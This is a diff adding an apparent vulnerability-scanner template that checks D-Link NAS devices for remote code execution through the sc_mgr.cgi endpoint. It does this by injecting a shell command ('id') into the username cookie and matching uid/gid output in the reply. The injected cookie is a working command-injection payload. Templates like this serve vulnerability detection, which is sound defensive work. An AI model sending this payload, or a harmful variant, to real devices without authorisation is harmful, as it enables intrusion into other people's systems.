@@ -1,0 +1,29 @@
+id: dlink-nas-rce
+info:
+  name: D-Link NAS `sc_mgr.cgi` - Remote Code Execution
+  severity: critical
+  tags:
+  - dlink
+  - nas
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'GET /cgi-bin/sc_mgr.cgi?cmd=SC_Get_Info HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: username=''& id &'';
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: and
+    regex:
+    - uid=([0-9(a-z)]+) gid=([0-9(a-z)]+)
+    - 404 not found
+  - type: status
+    status:
+    - 200
